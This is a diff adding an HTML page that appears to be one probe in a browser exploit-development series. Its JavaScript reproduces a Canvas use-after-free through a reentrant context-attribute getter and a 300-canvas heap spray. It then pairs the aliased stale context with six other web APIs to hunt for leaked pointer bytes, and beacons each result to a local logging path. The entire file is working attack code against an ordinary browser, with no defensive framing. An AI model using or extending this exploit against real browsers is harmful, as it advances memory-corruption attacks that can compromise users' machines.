@@ -1,0 +1,210 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p880 — Day 4 continuation: the fresh-fork hunt shifts to surfaces with
+// an unexplored interaction shape rather than unexplored API presence.
+//
+// The bench has 40+ probes mapped. The remaining opportunity is:
+// surfaces that WORK but haven't been stressed with INTERLEAVED /
+// RACE / CROSS-DOMAIN patterns. The Canvas UAF works; the question is
+// whether any interaction between two ALIVE primitives exposes a
+// pointer fragment.
+//
+// TARGETS:
+//   X1: MutationObserver + Canvas UAF pair — observe DOM mutations
+//       WHILE the canvas state-stack is stressed (the observer's own
+//       backing may carry pointer fragments during GC)
+//   X2: MessageChannel + Canvas UAF pair — send the canvas state via
+//       postMessage (structured-clone wraps the ArrayBuffer; the
+//       clone's heap backing may carry the engine's own pointer)
+//   X3: history.pushState + Canvas UAF pair — the history's state
+//       object can hold an arbitrary JS object; if we push a Canvas
+//       ArrayBuffer into history.state, the engine's serialization
+//       may anchor it differently
+//   X4: crypto.subtle.encrypt + Canvas UAF pair — encrypt the canvas
+//       pixel buffer AND the state-stack simultaneously; if the
+//       GCM tag crosses heap regions it may carry adjacent bytes
+//   X5: document.adoptedStyleSheets + Canvas UAF pair — the CSS-OM's
+//       adopted sheet's own backing, when stressed concurrently with
+//       the Canvas UAF, may exhibit pointer-shaped bytes in the
+//       cssRules readback
+//   X6: fullscreen-API-less — postMessage to a DIFFERENT window from
+//       the stale ctx (the cross-frame pointer channel)
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p880-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function main(){
+  bk('BOOT','Day 4 cross-primitive hunt');
+
+  // reproduce the alias pair (p812 law)
+  var c = document.createElement('canvas');
+  c.width = 48; c.height = 1;
+  var stale = null;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {get: function(){ stale = c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer', opts);
+  if (!stale){ bk('FAIL','no-stale'); return; }
+  var ctxs = [];
+  for (var i = 0; i < 300; i++){
+    var sc = document.createElement('canvas');
+    sc.width = 48; sc.height = 1;
+    var sx = sc.getContext('2d');
+    sx.lineWidth = 9999.99;
+    ctxs.push({canvas: sc, ctx: sx});
+  }
+  var lw1; try{ lw1 = stale.lineWidth; }catch(e){ lw1 = -1; }
+  if (Math.abs(lw1-9999.99)>=0.01){ bk('FAIL','no-reclaim'); return; }
+  for (var i2 = 0; i2 < ctxs.length; i2++) ctxs[i2].ctx.lineWidth = 1000 + i2;
+  var lw2; try{ lw2 = stale.lineWidth; }catch(e){ lw2 = -1; }
+  var idx = Math.round(lw2) - 1000;
+  if (!(idx >= 0 && idx < ctxs.length)){ bk('FAIL','no-alias'); return; }
+  var alias = ctxs[idx].ctx;
+  var aliasCanvas = ctxs[idx].canvas;
+  bk('S1-OK', 'aliasIdx=' + idx);
+
+  // X1: MutationObserver DURING canvas stress
+  try{
+    var moFired = 0;
+    var moTarget = document.createElement('div');
+    document.body.appendChild(moTarget);
+    var mo = new MutationObserver(function(muts){ moFired += muts.length; });
+    mo.observe(moTarget, {childList: true, attributes: true, subtree: true});
+    // stress canvas
+    for (var s1 = 0; s1 < 20; s1++){
+      alias.setTransform(s1 + 0.5, s1 + 0.6, s1 + 0.7, s1 + 0.8, s1 + 0.9, s1 + 1.0);
+      stale.setTransform(s1 + 1.5, s1 + 1.6, s1 + 1.7, s1 + 1.8, s1 + 1.9, s1 + 2.0);
+      moTarget.setAttribute('data-r' + s1, String(s1));
+      var tmp = document.createElement('span');
+      tmp.textContent = 'x' + s1;
+      moTarget.appendChild(tmp);
+    }
+    setTimeout(function(){
+      bk('X1', 'MutationObserver during canvas stress: fired=' + moFired);
+      mo.disconnect();
+      moTarget.remove();
+    }, 300);
+  }catch(e){ bk('X1-ERR', String(e).slice(0,60)); }
+
+  // X2: MessageChannel — cross-canvas structured-clone
+  try{
+    var mc = new MessageChannel();
+    var received = null;
+    mc.port1.onmessage = function(e){
+      received = e.data;
+      if (received && received.marker){
+        bk('X2', 'structured-clone msg: marker=' + received.marker +
+           ' payloadLen=' + (received.payload ? received.payload.byteLength : 'null') +
+           ' first=' + (received.payload ?
+             Array.prototype.slice.call(new Uint8Array(received.payload).slice(0, 6)) : ''));
+      }
+    };
+    mc.port2.onmessage = function(e){
+      if (e.data && e.data.marker){
+        mc.port2.postMessage(e.data);
+      }
+    };
+    // echo back through port2, sending the state-stack bytes
+    mc.port1.start();
+    mc.port2.start();
+    // build a payload from the canvas state (48x4 pixels = 768 bytes)
+    var pxData = stale.getImageData(0, 0, 48, 1);
+    var blob = new Uint8Array(pxData.data.buffer.slice(0));
+    mc.port1.postMessage({marker: 'P880-X2', payload: blob.buffer}, [blob.buffer]);
+  }catch(e){ bk('X2-ERR', String(e).slice(0,60)); }
+
+  // X3: history.pushState with canvas state
+  try{
+    var canvasState = {
+      idx: idx,
+      lw: stale.lineWidth,
+      transform: [stale.getTransform().a, stale.getTransform().f],
+      fillStyle: stale.fillStyle,
+      marker: 'P880-X3'
+    };
+    window.history.pushState(canvasState, '', '#p880x3');
+    var stateNow = window.history.state;
+    bk('X3', 'pushState with canvas state: state=' +
+       JSON.stringify(stateNow).slice(0, 80));
+    // clean up
+    window.history.replaceState(null, '', '');
+  }catch(e){ bk('X3-ERR', String(e).slice(0,60)); }
+
+  // X4: crypto encrypt the STATE STACK
+  try{
+    var stateBytes = new Uint8Array(192);
+    // fill with the current prop values as IEEE754 doubles
+    var props = [stale.lineWidth, stale.miterLimit, stale.globalAlpha,
+                 stale.shadowBlur, stale.shadowOffsetX, stale.shadowOffsetY,
+                 stale.lineDashOffset];
+    var dv = new DataView(stateBytes.buffer);
+    for (var p = 0; p < props.length && p < 24; p++){
+      dv.setFloat64(p * 8, props[p], true); // little-endian
+    }
+    var keyPromise = crypto.subtle.generateKey(
+      {name: 'AES-GCM', length: 128}, true, ['encrypt']);
+    keyPromise.then(function(key){
+      var iv = crypto.getRandomValues(new Uint8Array(12));
+      crypto.subtle.encrypt({name: 'AES-GCM', iv: iv}, key, stateBytes)
+        .then(function(enc){
+          var encU8 = new Uint8Array(enc);
+          var nzC = 0;
+          for (var t = 0; t < encU8.length; t++){ if (encU8[t] !== 0) nzC++; }
+          bk('X4', 'AES-GCM of state-stack: input=' + stateBytes.length +
+             ' output=' + encU8.length + ' nz=' + nzC +
+             ' first=' + hexSample(encU8, 0, 8));
+        });
+    });
+  }catch(e){ bk('X4-ERR', String(e).slice(0,60)); }
+
+  // X5: adoptedStyleSheets + canvas stress
+  try{
+    var cs = new CSSStyleSheet();
+    cs.replaceSync('/* stress */');
+    document.adoptedStyleSheets = [cs];
+    // stress canvas + CSS simultaneously
+    for (var s = 0; s < 8; s++){
+      cs.insertRule('.p880c' + s + ' { color: rgb(' + (s*32) + ',0,' + (255-s*32) + '); }', s);
+      alias.setTransform(s + 0.1, s + 0.2, s + 0.3, s + 0.4, s + 0.5, s + 0.6);
+    }
+    // read back CSS rules — if any rule text carries non-inserted bytes...
+    var rules = cs.cssRules;
+    var ruleTexts = [];
+    for (var r = 0; r < rules.length; r++){
+      ruleTexts.push(rules[r].cssText.slice(0, 30));
+    }
+    bk('X5', 'adopted-CSS during canvas stress: rules=' + rules.length +
+       ' [' + ruleTexts.join(' | ') + ']');
+  }catch(e){ bk('X5-ERR', String(e).slice(0,60)); }
+
+  // X6: cross-frame postMessage (the parent channel, second shape)
+  try{
+    var pmHandler2 = function(e){
+      if (e.data && e.data.p880){ 
+        bk('X6b', 'parent responded: ' + JSON.stringify(e.data).slice(0,60));
+        window.removeEventListener('message', pmHandler2);
+      }
+    };
+    window.addEventListener('message', pmHandler2);
+    // try with a specific origin
+    try{ window.parent.postMessage({p880: true, marker: 'X6'}, '*'); }catch(e){}
+    setTimeout(function(){
+      window.removeEventListener('message', pmHandler2);
+      bk('X6', 'cross-frame postMessage result: ' +
+         (pmHandler2._received ? 'echo' : 'no-parent-response'));
+      bk('DONE','Day 4 cross-primitive hunt complete');
+    }, 500);
+  }catch(e){ bk('X6-ERR', String(e).slice(0,60)); }
+
+  function hexSample(u8, off, n){
+    var s = '';
+    var end = Math.min(off+n, u8.length);
+    for (var i = off; i < end; i++) s += ('0' + u8[i].toString(16)).slice(-2);
+    return s;
+  }
+}
+main();
+</script>
+</body>
+</html>
